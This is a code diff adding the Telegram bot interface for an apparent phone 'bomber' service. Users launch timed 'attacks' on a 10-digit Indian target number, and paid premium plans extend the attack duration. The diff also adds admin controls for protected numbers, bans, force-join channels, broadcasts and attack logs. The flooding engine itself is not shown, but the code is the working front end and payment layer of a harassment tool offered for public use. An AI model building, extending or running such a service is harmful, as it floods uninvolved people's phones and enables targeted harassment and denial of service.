+async def unprotect_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args:
+        await update.message.reply_text("Usage: <code>/unprotect 9876543210</code>", parse_mode="HTML")
+        return
+
+    phone = context.args[0].strip()
+    removed = bomber.db.unprotect_number(phone, update.effective_user.id)
+    if removed:
+        await update.message.reply_text(f"🔓 Number <code>+91 {phone}</code> is no longer protected.", parse_mode="HTML")
+    else:
+        await update.message.reply_text("ℹ️ That number was not in the protected list.")
+
+
+async def protected_list_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    rows = bomber.db.get_protected_numbers()
+    if not rows:
+        await update.message.reply_text("🛡 No numbers are currently protected.")
+        return
+    lines = ["🛡 <b>PROTECTED NUMBERS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+    for r in rows[:30]:
+        lines.append(f"• <code>+91 {r['phone']}</code> — {r['reason'] or 'Protected'}")
+    await update.message.reply_text("\n".join(lines), parse_mode="HTML")
+
+
+async def grant_vip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if len(context.args) < 2 or not context.args[0].isdigit() or not context.args[1].isdigit():
+        await update.message.reply_text("Usage: <code>/grant &lt;user_id&gt; &lt;days&gt;</code>", parse_mode="HTML")
+        return
+
+    target_id = int(context.args[0])
+    days = int(context.args[1])
+    exp = bomber.db.set_premium_days(target_id, days, extend=True)
+    await update.message.reply_text(
+        f"💎 Granted <b>{days} days</b> of Premium to <code>{target_id}</code>.\n"
+        f"Expires: <b>{exp.strftime('%Y-%m-%d %H:%M')}</b>",
+        parse_mode="HTML",
+    )
+
+
+async def revoke_vip_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args or not context.args[0].isdigit():
+        await update.message.reply_text("Usage: <code>/revoke &lt;user_id&gt;</code>", parse_mode="HTML")
+        return
+
+    target_id = int(context.args[0])
+    bomber.db.revoke_premium(target_id)
+    await update.message.reply_text(f"🗑 Revoked Premium access from <code>{target_id}</code>.", parse_mode="HTML")
+
+
+async def ban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args or not context.args[0].isdigit():
+        await update.message.reply_text("Usage: <code>/ban &lt;user_id&gt;</code>", parse_mode="HTML")
+        return
+
+    target_id = int(context.args[0])
+    if target_id == ADMIN_ID:
+        await update.message.reply_text("❌ Cannot ban the primary admin.")
+        return
+    bomber.db.set_ban_status(target_id, True)
+    await update.message.reply_text(f"🔨 Banned user <code>{target_id}</code>.", parse_mode="HTML")
+
+
+async def unban_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args or not context.args[0].isdigit():
+        await update.message.reply_text("Usage: <code>/unban &lt;user_id&gt;</code>", parse_mode="HTML")
+        return
+
+    target_id = int(context.args[0])
+    bomber.db.set_ban_status(target_id, False)
+    await update.message.reply_text(f"✅ Unbanned user <code>{target_id}</code>.", parse_mode="HTML")
+
+
+async def add_channel_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args:
+        await update.message.reply_text(
+            "Usage: <code>/addchannel @ChannelUsername [https://t.me/...]</code>",
+            parse_mode="HTML",
+        )
+        return
+
+    chat_id = context.args[0].strip()
+    invite_link = context.args[1].strip() if len(context.args) > 1 else ""
+    title = chat_id
+    try:
+        lookup = int(chat_id) if chat_id.lstrip("-").isdigit() else chat_id
+        chat_obj = await context.bot.get_chat(lookup)
+        title = chat_obj.title or chat_id
+        if not invite_link and chat_obj.username:
+            invite_link = f"https://t.me/{chat_obj.username}"
+    except Exception:
+        pass
+
+    bomber.db.add_force_channel(chat_id, title=title, invite_link=invite_link)
+    await update.message.reply_text(f"📢 Added force-join channel: <b>{title}</b> (<code>{chat_id}</code>)", parse_mode="HTML")
+
+
+async def remove_channel_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    if not context.args:
+        await update.message.reply_text("Usage: <code>/remchannel @ChannelUsername</code>", parse_mode="HTML")
+        return
+
+    chat_id = context.args[0].strip()
+    removed = bomber.db.remove_force_channel(chat_id)
+    if removed:
+        await update.message.reply_text(f"🗑 Removed force-join channel <code>{chat_id}</code>.", parse_mode="HTML")
+    else:
+        await update.message.reply_text("ℹ️ Channel not found in force-join list.")
+
+
+async def logs_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not bomber.is_admin(update.effective_user.id):
+        return
+    rows = bomber.db.get_recent_logs(20)
+    if not rows:
+        await update.message.reply_text("📜 No activity logs yet.")
+        return
+
+    lines = ["📜 <b>RECENT ACTIVITY LOGS</b>", "━━━━━━━━━━━━━━━━━━━━"]
+    for r in rows:
+        ts = str(r["created_at"])[11:19] if r["created_at"] else ""
+        uid = r["user_id"] or "-"
+        lines.append(f"<code>[{ts}]</code> <b>{r['action']}</b> | uid:<code>{uid}</code> | {r['details'] or ''}")
+    await update.message.reply_text("\n".join(lines), parse_mode="HTML")
+
+
+# ==========================================
+# 🔘 CALLBACK QUERY ROUTER
+# ==========================================
+async def handle_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    if not query or not query.data:
+        return
+
+    data = query.data
+    user_id = query.from_user.id
+    await query.answer()
+
+    if data == "verify_join":
+        joined, missing = await check_force_join(context.bot, user_id)
+        if joined:
+            await query.edit_message_text("✅ Verification successful! Welcome.")
+            await start(update, context)
+        else:
+            await query.edit_message_text(
+                "❌ Still missing one or more required channels. Join them and tap Verify:",
+                reply_markup=build_force_join_markup(missing),
+            )
+        return
+
+    if not await ensure_user_allowed(update, context):
+        return
+
+    if data == "menu_home":
+        bomber.user_states.pop(user_id, None)
+        await start(update, context)
+    elif data == "menu_attack":
+        await show_attack_menu(update, context)
+    elif data == "menu_premium":
+        await show_premium_menu(update, context)
+    elif data == "menu_account":
+        await show_account_info(update, context)
+    elif data == "menu_referral":
+        await show_referral_info(update, context)
+    elif data.startswith("pkg_"):
+        pkg_key = data.split("_", 1)[1]
+        pkg = PREMIUM_PACKAGES.get(pkg_key)
+        if pkg:
+            await query.edit_message_text(
+                f"💎 <b>{pkg['name']}</b>\n"
+                f"• Duration: <b>{pkg['days']} days</b>\n"
+                f"• Price: <b>{pkg['price']}</b>\n\n"
+                f"Send your User ID (<code>{user_id}</code>) to Admin (<code>{ADMIN_ID}</code>) to activate.",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Back", callback_data="menu_premium")]]),
+                parse_mode="HTML",
+            )
+    elif data.startswith("dur_"):
+        choice = data.split("_", 1)[1]
+        if choice == "custom":
+            if not bomber.is_premium(user_id):
+                await query.edit_message_text(
+                    "🔒 Custom attack timer is a <b>Premium</b> feature.",
+                    reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("💎 View Plans", callback_data="menu_premium")]]),
+                    parse_mode="HTML",
+                )
+                return
+            bomber.user_states[user_id] = {"step": "awaiting_custom_duration"}
+            await query.edit_message_text(
+                f"⏱ Enter custom duration in minutes (<b>1</b> to <b>{PREMIUM_DURATION}</b>):",
+                parse_mode="HTML",
+            )
+        else:
+            duration = int(choice)
+            if not bomber.is_premium(user_id):
+                duration = min(duration, NORMAL_DURATION)
+            bomber.user_states[user_id] = {"step": "awaiting_phone", "duration": duration}
+            await query.edit_message_text(
+                f"🎯 Send the <b>10-digit</b> Indian target number:\n⏱ Duration: <b>{duration} min(s)</b>",
+                parse_mode="HTML",
+            )
+
+    # Admin callbacks
+    elif data.startswith("adm_") and bomber.is_admin(user_id):
+        if data == "adm_stats":
+            stats = bomber.db.get_stats()
+            logs = bomber.db.get_recent_logs(10)
+            log_lines = [
+                f"• <code>{r['action']}</code> ({r['user_id']}) {r['details'] or ''}"
+                for r in logs
+            ]
+            text = (
+                "📊 <b>SYSTEM STATS & RECENT LOGS</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                f"Total Users: <b>{stats['total_users']}</b>\n"
+                f"Active Premium: <b>{stats['active_premium']}</b>\n"
+                f"Banned Users: <b>{stats['banned_users']}</b>\n"
+                f"Protected Numbers: <b>{stats['protected_count']}</b>\n"
+                f"Total Attacks: <b>{stats['total_attacks']}</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                + ("\n".join(log_lines) if log_lines else "No recent logs.")
+            )
+            await query.edit_message_text(
+                text,
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_backup_now":
+            ok, details = hosting.backup_now("chore(db): manual backup from admin panel", force=True)
+            prefix = "✅" if ok else "❌"
+            await query.edit_message_text(
+                f"{prefix} <b>GitHub Backup Result</b>\n{details}",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_dbinfo":
+            local_kb = round(os.path.getsize(DB_NAME) / 1024, 2) if os.path.exists(DB_NAME) else 0
+            last_ok = hosting._state["last_ok"].strftime("%Y-%m-%d %H:%M:%S UTC") if hosting._state["last_ok"] else "never"
+            text = (
+                "🗄 <b>DATABASE & GITHUB SYNC INFO</b>\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                f"• <b>Enabled:</b> {'✅ Yes' if hosting.is_active() else '❌ No'}\n"
+                f"• <b>Repo:</b> <code>{hosting.GH_REPO or 'none'}</code> ({hosting.GH_BRANCH})\n"
+                f"• <b>Remote Path:</b> <code>{hosting._resolve_gh_path()}</code>\n"
+                f"• <b>Local Size:</b> {local_kb} KB\n"
+                f"• <b>Dirty Flag:</b> {'🟡 Yes' if hosting._dirty.is_set() else '🟢 Clean'}\n"
+                f"• <b>Total Pushes:</b> {hosting._state['pushes']}\n"
+                f"• <b>Last Backup:</b> {last_ok}\n"
+                f"• <b>Last SHA:</b> <code>{hosting._state['sha'] or 'none'}</code>\n"
+                f"• <b>Last Status:</b> {hosting._state['last_msg']}\n"
+                "━━━━━━━━━━━━━━━━━━━━"
+            )
+            await query.edit_message_text(
+                text,
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_protect_menu":
+            protected = bomber.db.get_protected_numbers()
+            listing = ", ".join(f"<code>{r['phone']}</code>" for r in protected[:15]) or "None"
+            bomber.user_states[user_id] = {"step": "admin_toggle_protect"}
+            await query.edit_message_text(
+                "🛡 <b>NUMBER PROTECTION</b>\n"
+                f"Protected: {listing}\n\n"
+                "Send a <b>10-digit number</b> to toggle protection (protect if unprotected, unprotect if protected):",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_vip_menu":
+            bomber.user_states[user_id] = {"step": "admin_vip_action"}
+            await query.edit_message_text(
+                "💎 <b>GRANT / REVOKE PREMIUM</b>\n"
+                "Send: <code>&lt;user_id&gt; &lt;days&gt;</code> to grant/extend\n"
+                "Or send: <code>revoke &lt;user_id&gt;</code> to remove access.",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_ban_menu":
+            bomber.user_states[user_id] = {"step": "admin_ban_action"}
+            await query.edit_message_text(
+                "🔨 <b>BAN / UNBAN USER</b>\n"
+                "Send: <code>ban &lt;user_id&gt;</code> or <code>unban &lt;user_id&gt;</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_channels_menu":
+            chs = bomber.db.get_force_channels()
+            ch_lines = [f"• <b>{c['title']}</b> (<code>{c['chat_id']}</code>)" for c in chs] or ["None configured."]
+            bomber.user_states[user_id] = {"step": "admin_channel_action"}
+            await query.edit_message_text(
+                "📢 <b>FORCE JOIN CHANNELS</b>\n"
+                + "\n".join(ch_lines)
+                + "\n\nSend: <code>add @channel</code> or <code>remove @channel</code>",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+        elif data == "adm_broadcast":
+            bomber.user_states[user_id] = {"step": "admin_broadcast_text"}
+            await query.edit_message_text(
+                "📣 <b>BROADCAST MESSAGE</b>\nSend the message text you want to broadcast to all active users:",
+                reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("⬅️ Admin Panel", callback_data="admin_panel")]]),
+                parse_mode="HTML",
+            )
+    elif data == "admin_panel" and bomber.is_admin(user_id):
+        bomber.user_states.pop(user_id, None)
+        await open_admin_panel(update, context)
+
+
+# ==========================================
+# 💬 TEXT MESSAGE HANDLER
+# ==========================================
+async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not update.message or not update.message.text:
+        return
+
+    user = update.effective_user
+    user_id = user.id
+    text = update.message.text.strip()
+
+    bomber.db.add_user(user_id, user.username, user.first_name)
+
+    if not await ensure_user_allowed(update, context):
+        return
+
+    if text == "🚀 Launch Attack":
+        await show_attack_menu(update, context)
+        return
+    if text == "🛑 Stop Attack":
+        await stop_command(update, context)
+        return
+    if text == "💎 Premium Plans":
+        await show_premium_menu(update, context)
+        return
+    if text == "👤 Account & Referrals":
+        await show_account_info(update, context)
+        return
+    if text == "🛠 Admin Panel" and bomber.is_admin(user_id):
+        await open_admin_panel(update, context)
+        return
+
+    state = bomber.user_states.get(user_id)
+    if not state:
+        return
+
+    step = state.get("step")
+
+    if step == "awaiting_custom_duration":
+        if not text.isdigit():
+            await update.message.reply_text(f"❌ Enter a valid number between 1 and {PREMIUM_DURATION}.")
+            return
+        mins = int(text)
+        if mins < 1 or mins > PREMIUM_DURATION:
+            await update.message.reply_text(f"❌ Duration must be between 1 and {PREMIUM_DURATION} minutes.")
+            return
+        bomber.user_states[user_id] = {"step": "awaiting_phone", "duration": mins}
+        await update.message.reply_text(
+            f"🎯 Custom timer set to <b>{mins} min(s)</b>.\nNow send the <b>10-digit</b> target number:",
+            parse_mode="HTML",
+        )
+        return
+
+    if step == "awaiting_phone":
+        if not text.isdigit() or len(text) != 10:
+            await update.message.reply_text("❌ Please send a valid <b>10-digit</b> Indian mobile number.", parse_mode="HTML")
+            return
+
+        duration = state.get("duration", NORMAL_DURATION)
+        bomber.user_states.pop(user_id, None)
+        result_msg = await bomber.start_bombing(user_id, text, duration)
+        await update.message.reply_text(result_msg, parse_mode="HTML")
+        return
+
+    if bomber.is_admin(user_id):
+        if step == "admin_toggle_protect":
+            if not text.isdigit() or len(text) != 10:
+                await update.message.reply_text("❌ Send a valid 10-digit number.")
+                return
+            bomber.user_states.pop(user_id, None)
+            if bomber.db.is_number_protected(text):
+                bomber.db.unprotect_number(text, user_id)
+                await update.message.reply_text(f"🔓 Unprotected <code>+91 {text}</code>.", parse_mode="HTML")
+            else:
+                bomber.db.protect_number(text, user_id)
+                await update.message.reply_text(f"🛡 Protected <code>+91 {text}</code>.", parse_mode="HTML")
+            return
+
+        if step == "admin_vip_action":
+            parts = text.split()
+            bomber.user_states.pop(user_id, None)
+            if len(parts) == 2 and parts[0].lower() == "revoke" and parts[1].isdigit():
+                tid = int(parts[1])
+                bomber.db.revoke_premium(tid)
+                await update.message.reply_text(f"🗑 Revoked Premium from <code>{tid}</code>.", parse_mode="HTML")
+            elif len(parts) == 2 and parts[0].isdigit() and parts[1].isdigit():
+                tid, days = int(parts[0]), int(parts[1])
+                exp = bomber.db.set_premium_days(tid, days, extend=True)
+                await update.message.reply_text(
+                    f"💎 Granted <b>{days} days</b> to <code>{tid}</code> (until {exp.strftime('%Y-%m-%d %H:%M')}).",
+                    parse_mode="HTML",
+                )
+            else:
+                await update.message.reply_text("❌ Invalid format. Use <code>&lt;user_id&gt; &lt;days&gt;</code> or <code>revoke &lt;user_id&gt;</code>.", parse_mode="HTML")
+            return
+
+        if step == "admin_ban_action":
+            parts = text.split()
+            bomber.user_states.pop(user_id, None)
+            if len(parts) == 2 and parts[1].isdigit():
+                action, tid = parts[0].lower(), int(parts[1])
+                if action == "ban" and tid != ADMIN_ID:
+                    bomber.db.set_ban_status(tid, True)
+                    await update.message.reply_text(f"🔨 Banned <code>{tid}</code>.", parse_mode="HTML")
+                    return
+                if action == "unban":
+                    bomber.db.set_ban_status(tid, False)
+                    await update.message.reply_text(f"✅ Unbanned <code>{tid}</code>.", parse_mode="HTML")
+                    return
+            await update.message.reply_text("❌ Invalid format. Use <code>ban &lt;id&gt;</code> or <code>unban &lt;id&gt;</code>.", parse_mode="HTML")
+            return
+
+        if step == "admin_channel_action":
+            parts = text.split()
+            bomber.user_states.pop(user_id, None)
+            if len(parts) >= 2 and parts[0].lower() == "add":
+                ch = parts[1]
+                link = parts[2] if len(parts) > 2 else ""
+                bomber.db.add_force_channel(ch, title=ch, invite_link=link)
+                await update.message.reply_text(f"📢 Added channel <code>{ch}</code>.", parse_mode="HTML")
+                return
+            if len(parts) == 2 and parts[0].lower() == "remove":
+                bomber.db.remove_force_channel(parts[1])
+                await update.message.reply_text(f"🗑 Removed channel <code>{parts[1]}</code>.", parse_mode="HTML")
+                return
+            await update.message.reply_text("❌ Use <code>add @channel</code> or <code>remove @channel</code>.", parse_mode="HTML")
+            return
+
+        if step == "admin_broadcast_text":
+            bomber.user_states.pop(user_id, None)
+            user_ids = bomber.db.get_all_user_ids()
+            sent, failed = 0, 0
+            status_msg = await update.message.reply_text(f"📣 Broadcasting to {len(user_ids)} users...")
+            for uid in user_ids:
+                try:
+                    await context.bot.send_message(chat_id=uid, text=text, parse_mode="HTML")
+                    sent += 1
+                    await asyncio.sleep(0.05)
+                except Exception:
+                    failed += 1
+            bomber.db.log_activity(user_id, "BROADCAST", f"sent={sent} failed={failed}")
+            await status_msg.edit_text(f"✅ Broadcast complete: <b>{sent}</b> sent, <b>{failed}</b> failed.", parse_mode="HTML")
+            return
+
+
+# ==========================================
+# 🏁 MAIN EXECUTION
+# ==========================================
+def main():
+    app = Application.builder().token(BOT_TOKEN).build()
+
+    # User commands
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CommandHandler("stop", stop_command))
+
+    # Admin commands
+    app.add_handler(CommandHandler("admin", open_admin_panel))
+    app.add_handler(CommandHandler("backup", backup_cmd))
+    app.add_handler(CommandHandler("dbinfo", dbinfo_cmd))
+    app.add_handler(CommandHandler("protect", protect_cmd))
+    app.add_handler(CommandHandler("unprotect", unprotect_cmd))
+    app.add_handler(CommandHandler("protected", protected_list_cmd))
+    app.add_handler(CommandHandler("grant", grant_vip_cmd))
+    app.add_handler(CommandHandler("revoke", revoke_vip_cmd))
+    app.add_handler(CommandHandler("ban", ban_cmd))
+    app.add_handler(CommandHandler("unban", unban_cmd))
+    app.add_handler(CommandHandler("addchannel", add_channel_cmd))
+    app.add_handler(CommandHandler("remchannel", remove_channel_cmd))
+    app.add_handler(CommandHandler("logs", logs_cmd))
+
+    # Callbacks & text
+    app.add_handler(CallbackQueryHandler(handle_callback))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
+
+    logger.info("Bot is running...")
+    app.run_polling()
+
+
+if __name__ == "__main__":
+    main()
